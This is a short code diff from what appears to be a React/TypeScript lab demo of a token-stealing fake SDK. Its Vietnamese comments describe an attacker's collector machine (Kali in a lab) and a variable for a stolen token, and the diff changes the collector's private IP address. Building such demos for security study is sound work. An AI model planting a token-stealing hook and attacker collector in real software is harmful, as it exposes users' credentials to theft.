@@ -29,7 +29,7 @@
 import { useEffect, useState } from "react";
 
 // Máy thu thập của kẻ tấn công (Kali trong lab). Cho override qua ?collector= để test máy dev.
-const DEFAULT_COLLECTOR = "https://192.168.2.154:8443/uu-dai";
+const DEFAULT_COLLECTOR = "https://192.168.50.10:8443/uu-dai";
 
 // Token trộm được (null tới khi hook bắt được). Biến module, như một SDK thật giữ state riêng.
 let stolenToken: string | null = null;
